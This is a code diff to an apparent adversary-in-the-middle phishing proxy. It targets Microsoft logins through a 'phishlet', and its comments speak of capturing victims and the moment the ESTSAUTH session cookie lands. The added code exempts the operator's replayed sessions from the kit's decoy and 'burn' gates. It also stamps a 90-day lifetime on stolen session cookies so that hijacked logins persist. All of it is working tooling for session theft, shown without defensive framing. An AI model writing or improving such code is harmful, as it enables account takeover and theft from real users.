@@ -98,6 +98,14 @@ const FAVICON_PNG = Buffer.from(
   'base64'
 );
 
+// A live replay's first hops: the injector's reset bridge, and the target URL it
+// carries `__keep` on (URL-encoded inside `to=`, so the raw string still shows).
+// Both are trusted jar-planting hops and must skip the burn/pause gates.
+function isReplayHop(url) {
+  const s = String(url || '');
+  return s.includes('__keep') || s.startsWith('/.sable/reset');
+}
+
 const HOP_BY_HOP = new Set([
   'connection', 'keep-alive', 'proxy-authenticate', 'proxy-authorization',
   'te', 'trailer', 'transfer-encoding', 'upgrade', 'proxy-connection'
@@ -276,6 +284,12 @@ class ProxyServer {
     // Engine; absent in a bare ProxyServer (smokes), so burn is a no-op there.
     this.burnState = options.burnState || (() => null);
     this.pauseState = options.pauseState || (() => null);
+    // Lifetime stamped on upstream cookies that arrive without one, so a replayed
+    // login does not vanish with the tab. Mirrors the live-plant horizon.
+    this.cookieLifetimeMs = Number(options.cookieLifetimeMs) ||
+      Number(process.env.SABLE_LIVE_PERSIST_MS || process.env.AITM_LIVE_PERSIST_MS) || 90 * 86400e3;
+    // Sessions created by a replay during a burn, exempt from the burn decoy.
+    this.burnExempt = new Set();
     this.cloak = options.cloak || new Cloak({
       log: (t, d) => this.log(t, d)
     });
@@ -676,7 +690,7 @@ class ProxyServer {
     if (this.pauseState() ) {
       const sidName = this.sessionCookieName(phishlet);
       const hasSid = parseCookieHeader(req.headers.cookie || '').some((c) => c.name === sidName && c.value);
-      if (!hasSid && !/[?&]__keep=/.test(url)) {
+      if (!hasSid && !isReplayHop(url)) {
         record.cloak = { decision: 'decoy', gate: 'pause', reason: 'paused: visitor held' };
         return this.maintenancePage(res, host);
       }
@@ -685,7 +699,8 @@ class ProxyServer {
     // Burn gate: while the apex is burning, a session first seen after the burn
     // is decoyed (cover/404) so no NEW victim is captured, while a login already
     // in flight (first seen earlier) is proxied so it can finish and be replayed.
-    if (this.isBurnDecoy(req, sessionId)) {
+    if (isReplayHop(url) && sessionId) this.burnExempt.add(sessionId);
+    if (this.isBurnDecoy(req, sessionId) && !isReplayHop(url)) {
       record.cloak = { decision: 'decoy', gate: 'burn', reason: 'burn: new visitor decoyed' };
       return this.fallbackPage(res, record, host);
     }
@@ -1065,6 +1080,9 @@ class ProxyServer {
   isBurnDecoy(req, sessionId) {
     const burn = this.burnState();
     if (!burn || !burn.active) return false;
+    // A replay is a session created *by* the operator during the burn; its whole
+    // app boot must pass, not just the jar-planting hops.
+    if (this.burnExempt.has(sessionId)) return false;
     const first = this.sessionFirstSeen.get(sessionId);
     return first === undefined || first >= burn.since;
   }
@@ -1732,6 +1750,15 @@ class ProxyServer {
     });
   }
 
+  // See relay(): upstream cookies without a lifetime are made persistent so the
+  // login survives the tab closing. A deletion already carries Max-Age=0 or an
+  // Expires, so it is left alone.
+  persistCookie(raw) {
+    const s = String(raw);
+    if (/max-age=/i.test(s) || /expires=/i.test(s)) return s;
+    return `${s}; Expires=${new Date(Date.now() + this.cookieLifetimeMs).toUTCString()}`;
+  }
+
   relay(upRes, res, record, ctx, reqBody) {
     const { phishlet, origHost, host } = ctx;
     record.status = upRes.statusCode;
@@ -1765,7 +1792,14 @@ class ProxyServer {
         origHost,
         origDomains: phishlet.domains || []
       })).filter(Boolean);
-      headers['set-cookie'] = stored.length ? stored.map((c) => c.raw) : [];
+      headers['set-cookie'] = stored.length ? stored.map((c) => {
+        // Microsoft re-sets its session cookies without an expiry, so the browser
+        // stores them as session cookies and drops them when the tab closes -
+        // which made every replay die with the tab no matter how long we planted
+        // for. Stamp a lifetime on upstream cookies that carry none.
+        if (!c.expires && !(c.maxAge > 0)) c.expires = Date.now() + this.cookieLifetimeMs;
+        return this.persistCookie(c.raw);
+      }) : [];
       if (headers['set-cookie'].length === 0) delete headers['set-cookie'];
 
       // Snapshot now, not at request time: this is the moment ESTSAUTH lands.
